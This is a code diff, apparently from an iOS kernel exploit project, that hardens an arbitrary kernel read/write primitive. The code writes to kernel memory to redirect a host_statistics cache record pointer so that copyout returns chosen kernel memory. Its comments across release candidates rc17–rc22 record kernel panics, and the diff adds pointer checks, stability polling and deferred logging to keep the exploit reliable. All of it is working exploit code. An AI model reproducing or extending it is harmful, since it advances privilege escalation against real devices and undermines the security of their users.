@@ -129,6 +129,20 @@ static BOOL IsCanonicalKernelAddress(uint64_t address) {
         0xffff800000000000ULL;
 }
 
+// Pointers observed through the host-statistics cache and adopted as a bulk
+// baseline must lie in the real kernel virtual region: image/static data
+// (0xfffffff0...) or kernel heap (0xffffffdc... in the 24B119 zone map).
+// Poison-shaped values like 0xffffffcefeedfb00 pass the 48-bit canonical test
+// but are never mapped; adopting one makes the next host_statistics flavor-3
+// copyout fault.  rc22: floor lowered from 0xffffffe0... to 0xffffffd0...
+// so the whole heap is accepted while the 0xffffffce poison band is refused;
+// bulkReadAtAddress now applies this check before retargeting the pointer.
+#define KRW_KERNEL_POINTER_FLOOR UINT64_C(0xffffffd000000000)
+static BOOL IsPlausibleKernelPointer(uint64_t address) {
+    return (address & UINT64_C(0xffff000000000000)) ==
+        UINT64_C(0xffff000000000000) && address >= KRW_KERNEL_POINTER_FLOOR;
+}
+
 // Both 24B156 socket targets use 39 virtual-address bits. Saved process and
 // file pointers can carry authentication bits above bit 38. The read address
 // comes from the low 39 bits and their sign bit.
@@ -807,11 +821,37 @@ static BOOL RelayBytesEqual(NSData *left, NSData *right,
     uint64_t _bulkReadAckCurrentData;
     BOOL _bulkReadAckPointerUncertain;
     BOOL _bulkReadAckReady;
+    // rc20: the acknowledgement record is pointed at the primary record's
+    // base, so every acknowledgement also returns the primary record's own
+    // bookkeeping (stamp/counter/limit/data/count).
+    uint64_t _bulkReadAckStamp;
+    uint64_t _bulkReadAckHits;
+    uint64_t _bulkReadAckLimit;
+    uint32_t _bulkReadAckCapacity;
     NSUInteger _bulkReadWindowCount;
     NSUInteger _bulkReadPointerPollCount;
     NSUInteger _bulkReadValuePollCount;
     uint64_t _bulkReadSessionStartTicks;
     BOOL _bulkReadBufferedLogging;
+    // rc18: between a pointer retarget write and the flavor copyout that
+    // dereferences it, do no allocation and no durable I/O.  Each durable
+    // line is an open+write+fsync+close (measured ~100-200 ms on device),
+    // which left the host-statistics record pointer exposed long enough for
+    // delayed ANE teardown to overwrite it (rc17 panic: far
+    // 0xffffffe9ffc2f700 after a correct ACK).  The ACK/POINTER records are
+    // stashed here and emitted once the copyout has returned.
+    BOOL _bulkDeferLog;
+    BOOL _bulkDeferAckPending;
+    BOOL _bulkDeferPointerPending;
+    uint64_t _bulkDeferTarget;
+    uint64_t _bulkDeferPrevious;
+    uint64_t _bulkDeferSettleMs;
+    NSUInteger _bulkDeferPolls;
+    uint64_t _bulkDeferStamp;
+    uint64_t _bulkDeferHits;
+    uint64_t _bulkDeferLimit;
+    NSString *_bulkDeferPhase;
+    NSString *_bulkDeferRoute;
     // Keep setup records in order and sync them at bounded checkpoints.
     // This covers the exact-write scratch and the later socket bootstrap.
     BOOL _bootstrapBufferedLogging;
@@ -4021,8 +4061,11 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         // H12's carrier returns only after both stores are visible, so its
         // successful zero load can be released as soon as the cache confirms
         // the final pointer.
+        // rc20: observe the primary record's BASE, not just its pointer
+        // field, so the 48-byte acknowledgement copy also carries the record
+        // bookkeeping (stamp/counter/limit/capacity) alongside the pointer.
         redirected = [self bootstrapWrite64AtAddress:ackControl + 0x18
-                                               value:primaryPointerField
+                                               value:control
                                       zeroLoadResult:&ackZeroResult
                                        maxLoadResult:&ackMaxResult
                                                error:&ackError];
@@ -4030,12 +4073,12 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         // H18 must retain its bounded settle here: this cache cannot safely
         // observe its own temporarily zero pointer. iPad uses direct exact.
         redirected = [self write64AtAddress:ackControl + 0x18
-                                      value:primaryPointerField
+                                      value:control
                                       error:&ackError];
     }
     uint64_t observedPointer = 0;
     if (redirected) {
-        _bulkReadAckCurrentData = primaryPointerField;
+        _bulkReadAckCurrentData = control;
         _bulkReadAckPointerUncertain = NO;
         redirected = [self copyBulkReadAcknowledgedPointer:&observedPointer
                                                      error:&ackError];
@@ -4049,10 +4092,12 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             uint64_t observedEnd = 0;
             BOOL adoptable =
                 IsCanonicalKernelAddress(observedPointer) &&
+                IsPlausibleKernelPointer(observedPointer) &&
                 !__builtin_add_overflow(observedPointer,
                                         (uint64_t)windowSize - 1,
                                         &observedEnd) &&
-                IsCanonicalKernelAddress(observedEnd);
+                IsCanonicalKernelAddress(observedEnd) &&
+                IsPlausibleKernelPointer(observedEnd);
             if (adoptable) {
                 [self emit:[NSString stringWithFormat:
                     @"KBULK ADOPT primary=%@ expected=%@",
@@ -4092,9 +4137,9 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     [self releaseObservedLoadResult:ackMaxResult phase:@"ack-pointer-max"];
     _bulkReadAckReady = YES;
     [self emit:[NSString stringWithFormat:
-        @"KBULK ACK_READY control=%@ data=%@ observes=%@ flavor=%u count=%u",
+        @"KBULK ACK_READY control=%@ data=%@ observes=%@ base=1 flavor=%u count=%u",
         Hex64(ackControl), Hex64(ackOriginalData),
-        Hex64(primaryPointerField), _profile->bulkReadAckFlavor,
+        Hex64(control), _profile->bulkReadAckFlavor,
         _profile->bulkReadAckCount]];
 
     NSError *freezeError = nil;
@@ -4129,6 +4174,21 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                          code:84 error:error];
     }
 
+    // rc20: read the primary record back through the acknowledgement channel
+    // right after the freeze so the log shows whether the stamp/counter
+    // freeze actually landed (expect stamp=0xffffffffffffffff, counter>=256).
+    uint64_t stateProbe = 0;
+    NSError *stateError = nil;
+    if ([self copyBulkReadAcknowledgedPointer:&stateProbe error:&stateError]) {
+        [self emit:[NSString stringWithFormat:
+            @"KBULK STATE stamp=%@ counter=%llu limit=%llu data=%@ capacity=%u frozen=%d",
+            Hex64(_bulkReadAckStamp),
+            (unsigned long long)_bulkReadAckHits,
+            (unsigned long long)_bulkReadAckLimit,
+            Hex64(stateProbe), _bulkReadAckCapacity,
+            (_bulkReadAckStamp == UINT64_MAX && _bulkReadAckHits >= 0x100)]];
+    }
+
     [self emit:[NSString stringWithFormat:
         @"KBULK BEGIN control=%@ data=%@ flavor=%u count=%u window=0x%lx ack=1",
         Hex64(control), Hex64(originalData), _profile->bulkReadFlavor,
@@ -4156,13 +4216,20 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         _profile->bulkReadAckFlavor, _profile->bulkReadAckCount, 1,
         &hostReturn, &hostCount);
     ++_bulkReadPointerPollCount;
-    if (!snapshot || snapshot.length < sizeof(uint64_t)) {
+    if (!snapshot || snapshot.length < 0x28) {
         return [self fail:[NSString stringWithFormat:
             @"bulk acknowledgement copy failed kr=0x%x count=%u",
             hostReturn, hostCount] code:85 error:error];
     }
+    // rc20: the acknowledgement record is redirected at the primary record
+    // base; the 48-byte snapshot is {stamp, counter, limit, data, capacity}.
+    const uint8_t *bytes = snapshot.bytes;
     uint64_t observed = 0;
-    memcpy(&observed, snapshot.bytes, sizeof(observed));
+    memcpy(&observed, bytes + 0x18, sizeof(observed));
+    memcpy(&_bulkReadAckStamp, bytes + 0x00, sizeof(_bulkReadAckStamp));
+    memcpy(&_bulkReadAckHits, bytes + 0x08, sizeof(_bulkReadAckHits));
+    memcpy(&_bulkReadAckLimit, bytes + 0x10, sizeof(_bulkReadAckLimit));
+    memcpy(&_bulkReadAckCapacity, bytes + 0x20, sizeof(_bulkReadAckCapacity));
     if (value) *value = observed;
     return YES;
 }
@@ -4184,10 +4251,105 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         }
         ++polls;
         if (observed == value) {
-            [self emit:[NSString stringWithFormat:
-                @"KBULK ACK phase=%@ value=%@ polls=%lu elapsed_ms=%llu",
-                phase ?: @"retarget", Hex64(value), (unsigned long)polls,
-                ElapsedMilliseconds(start)]];
+            // rc20: the acknowledgement now also reports the primary record's
+            // own bookkeeping.  A healthy frozen record has stamp == ~0 and
+            // counter >= 0x100, so the kernel's cache-hit path can only copy
+            // FROM this pointer and never writes a fresh result INTO it.  If
+            // either field was reset, a cache refresh/miss ran since the
+            // session started; report it instead of trusting the pointer.
+            if (_bulkReadAckStamp != UINT64_MAX || _bulkReadAckHits < 0x100) {
+                return [self fail:[NSString stringWithFormat:
+                    @"bulk record unfrozen phase=%@ stamp=%@ counter=%llu "
+                     "limit=%llu capacity=%u value=%@",
+                    phase ?: @"retarget", Hex64(_bulkReadAckStamp),
+                    (unsigned long long)_bulkReadAckHits,
+                    (unsigned long long)_bulkReadAckLimit,
+                    _bulkReadAckCapacity, Hex64(value)]
+                             code:85 error:error];
+            }
+            // rc19: the rc17 and rc18 panics both showed the flavor-3 record
+            // pointer field holding a different, stack-shaped value by the
+            // time the kernel dereferenced it for the copyout, even though
+            // this acknowledgement had just confirmed it held `value`.  The
+            // replacement happens outside our logging (rc18 removed the
+            // fsyncs from the window and disabled the rejected-model unload
+            // scrub, and it still happened on the first read).  Before we
+            // let the kernel follow the pointer, watch the field for a short
+            // interval through the acknowledgement cache only (that path
+            // never dereferences the record pointer).  If something rewrites
+            // it, fail safely instead of taking a kernel data abort.
+            // rc21: rc20 showed the record bookkeeping stayed frozen while
+            // the data pointer still ended up holding a poison-shaped value
+            // (0xffffffcefeedfb00) at the flavor-3 copyout.  If something
+            // writes that field late (for example an asynchronously-completing
+            // ANE store or a kernel poison sweep), a 20 ms watch can end before
+            // it lands.  Watch the field for 200 ms before trusting it.
+            uint64_t stableStart = mach_absolute_time();
+            NSUInteger stablePolls = 0;
+            BOOL stable = YES;
+            uint64_t changedTo = value;
+            while (ElapsedMilliseconds(stableStart) < 200) {
+                usleep(2000);
+                NSError *stableError = nil;
+                uint64_t again = 0;
+                if (![self copyBulkReadAcknowledgedPointer:&again
+                                                     error:&stableError]) {
+                    return [self fail:[NSString stringWithFormat:
+                        @"bulk pointer stability poll failed: %@",
+                        stableError.localizedDescription ?: @"unknown"]
+                                     code:85 error:error];
+                }
+                ++stablePolls;
+                if (again != value) {
+                    stable = NO;
+                    changedTo = again;
+                    break;
+                }
+            }
+            if (stable) {
+                // rc21: one last acknowledgement poll with no sleep in between,
+                // so the field is re-read as close as possible to the flavor-3
+                // copyout that will dereference it.
+                NSError *lastError = nil;
+                uint64_t last = 0;
+                if (![self copyBulkReadAcknowledgedPointer:&last
+                                                     error:&lastError]) {
+                    return [self fail:[NSString stringWithFormat:
+                        @"bulk pointer final poll failed: %@",
+                        lastError.localizedDescription ?: @"unknown"]
+                                     code:85 error:error];
+                }
+                if (last != value) {
+                    stable = NO;
+                    changedTo = last;
+                }
+            }
+            if (!stable) {
+                return [self fail:[NSString stringWithFormat:
+                    @"bulk pointer unstable phase=%@ wanted=%@ changed_to=%@ "
+                     "stable_polls=%lu elapsed_ms=%llu",
+                    phase ?: @"retarget", Hex64(value), Hex64(changedTo),
+                    (unsigned long)stablePolls,
+                    ElapsedMilliseconds(stableStart)] code:85 error:error];
+            }
+            if (_bulkDeferLog) {
+                _bulkDeferAckPending = YES;
+                _bulkDeferTarget = value;
+                _bulkDeferPolls = polls;
+                _bulkDeferSettleMs = ElapsedMilliseconds(start);
+                _bulkDeferPhase = phase;
+                _bulkDeferStamp = _bulkReadAckStamp;
+                _bulkDeferHits = _bulkReadAckHits;
+                _bulkDeferLimit = _bulkReadAckLimit;
+            } else {
+                [self emit:[NSString stringWithFormat:
+                    @"KBULK ACK phase=%@ value=%@ polls=%lu elapsed_ms=%llu "
+                     @"stamp=%@ counter=%llu limit=%llu",
+                    phase ?: @"retarget", Hex64(value), (unsigned long)polls,
+                    ElapsedMilliseconds(start), Hex64(_bulkReadAckStamp),
+                    (unsigned long long)_bulkReadAckHits,
+                    (unsigned long long)_bulkReadAckLimit]];
+            }
             return YES;
         }
         usleep(1000);
@@ -4256,19 +4418,55 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         return NO;
     }
     uint64_t settleMs = ElapsedMilliseconds(waitStart);
-    [self releaseObservedLoadResult:zeroResult
-                              phase:[NSString stringWithFormat:
-                                  @"pointer-%@-zero", phase ?: @"retarget"]];
-    [self releaseObservedLoadResult:maxResult
-                              phase:[NSString stringWithFormat:
-                                  @"pointer-%@-max", phase ?: @"retarget"]];
+    // rc18: format strings only when there is a live handle; the rejected
+    // post-store path always has programHandle == 0, and the two
+    // stringWithFormat: calls otherwise sat inside the critical window.
+    if (zeroResult.programHandle != 0) {
+        [self releaseObservedLoadResult:zeroResult phase:@"pointer-zero"];
+    }
+    if (maxResult.programHandle != 0) {
+        [self releaseObservedLoadResult:maxResult phase:@"pointer-max"];
+    }
     _bulkReadCurrentData = value;
     _bulkReadPointerUncertain = NO;
-    [self emit:[NSString stringWithFormat:
-        @"KBULK POINTER phase=%@ from=%@ to=%@ route=%@ settle_ms=%llu ack=1",
-        phase ?: @"retarget", Hex64(previous), Hex64(value), route,
-        settleMs]];
+    if (_bulkDeferLog) {
+        _bulkDeferPointerPending = YES;
+        _bulkDeferPrevious = previous;
+        _bulkDeferTarget = value;
+        _bulkDeferRoute = route;
+        _bulkDeferPhase = phase;
+        _bulkDeferSettleMs = settleMs;
+    } else {
+        [self emit:[NSString stringWithFormat:
+            @"KBULK POINTER phase=%@ from=%@ to=%@ route=%@ settle_ms=%llu ack=1",
+            phase ?: @"retarget", Hex64(previous), Hex64(value), route,
+            settleMs]];
+    }
     return YES;
+}
+
+- (void)emitDeferredBulkLog:(NSString *)fallbackPhase {
+    if (_bulkDeferAckPending) {
+        _bulkDeferAckPending = NO;
+        [self emit:[NSString stringWithFormat:
+            @"KBULK ACK phase=%@ value=%@ polls=%lu elapsed_ms=%llu "
+             @"stamp=%@ counter=%llu limit=%llu",
+            _bulkDeferPhase ?: fallbackPhase ?: @"retarget",
+            Hex64(_bulkDeferTarget), (unsigned long)_bulkDeferPolls,
+            _bulkDeferSettleMs, Hex64(_bulkDeferStamp),
+            (unsigned long long)_bulkDeferHits,
+            (unsigned long long)_bulkDeferLimit]];
+    }
+    if (_bulkDeferPointerPending) {
+        _bulkDeferPointerPending = NO;
+        [self emit:[NSString stringWithFormat:
+            @"KBULK POINTER phase=%@ from=%@ to=%@ route=%@ settle_ms=%llu ack=1",
+            _bulkDeferPhase ?: fallbackPhase ?: @"retarget",
+            Hex64(_bulkDeferPrevious), Hex64(_bulkDeferTarget),
+            _bulkDeferRoute ?: @"unknown", _bulkDeferSettleMs]];
+    }
+    _bulkDeferPhase = nil;
+    _bulkDeferRoute = nil;
 }
 
 - (BOOL)bulkReadAtAddress:(uint64_t)address
@@ -4290,6 +4488,18 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         !IsCanonicalKernelAddress(requestedEnd)) {
         return [self fail:@"bulk read kernel range overflow"
                          code:85 error:error];
+    }
+    // rc22: never hand an implausible address to the kernel copyout.  The
+    // flavor-3 record pointer is written first and the kernel dereferences
+    // it; a poison-shaped value followed from a speculative field probe
+    // (build 39: thread+0x1d0 read 0xffffffcefeedfad0, +0x30 landed on
+    // 0xffffffcefeedfb00) otherwise takes a data abort.  Fail the read and
+    // let the caller skip the candidate instead.
+    if (!IsPlausibleKernelPointer(address) ||
+        !IsPlausibleKernelPointer(requestedEnd)) {
+        return [self fail:[NSString stringWithFormat:
+            @"bulk read refused: implausible kernel address %@",
+            Hex64(address)] code:85 error:error];
     }
     if (ElapsedMilliseconds(_bulkReadSessionStartTicks) >
         kBulkReadSessionLimitMilliseconds) {
@@ -4320,10 +4530,26 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         size_t sourceOffset = (size_t)(cursor - windowStart);
         amount = MIN(amount, windowSize - sourceOffset);
         BOOL didRetarget = _bulkReadCurrentData != windowStart;
-        if (didRetarget &&
-            ![self setBulkReadDataPointer:windowStart forceExact:NO
-                                    phase:@"read" error:error]) {
-            return NO;
+        if (didRetarget) {
+            // rc18: hold the ACK/POINTER log lines until the flavor copyout
+            // has completed; no durable append (and its fsync) may sit
+            // between the retarget store and the kernel's copy from that
+            // pointer.
+            _bulkDeferAckPending = NO;
+            _bulkDeferPointerPending = NO;
+            _bulkDeferTarget = 0;
+            _bulkDeferPrevious = 0;
+            _bulkDeferSettleMs = 0;
+            _bulkDeferPolls = 0;
+            _bulkDeferPhase = nil;
+            _bulkDeferRoute = nil;
+            _bulkDeferLog = YES;
+            if (![self setBulkReadDataPointer:windowStart forceExact:NO
+                                         phase:@"read" error:error]) {
+                _bulkDeferLog = NO;
+                [self emitDeferredBulkLog:@"read"];
+                return NO;
+            }
         }
 
         uint32_t words[HOST_VM_INFO64_COUNT] = {0};
@@ -4333,10 +4559,16 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             words, &hostCount);
         if (hostReturn != KERN_SUCCESS ||
             hostCount != _profile->bulkReadCount) {
+            _bulkDeferLog = NO;
+            [self emitDeferredBulkLog:@"read"];
             return [self fail:[NSString stringWithFormat:
                 @"bulk copyout %@ failed kr=0x%x count=%u",
                 Hex64(windowStart), hostReturn, hostCount]
                              code:85 error:error];
+        }
+        if (didRetarget) {
+            _bulkDeferLog = NO;
+            [self emitDeferredBulkLog:@"read"];
         }
         memcpy(destination, (const uint8_t *)words + sourceOffset, amount);
         ++_bulkReadWindowCount;
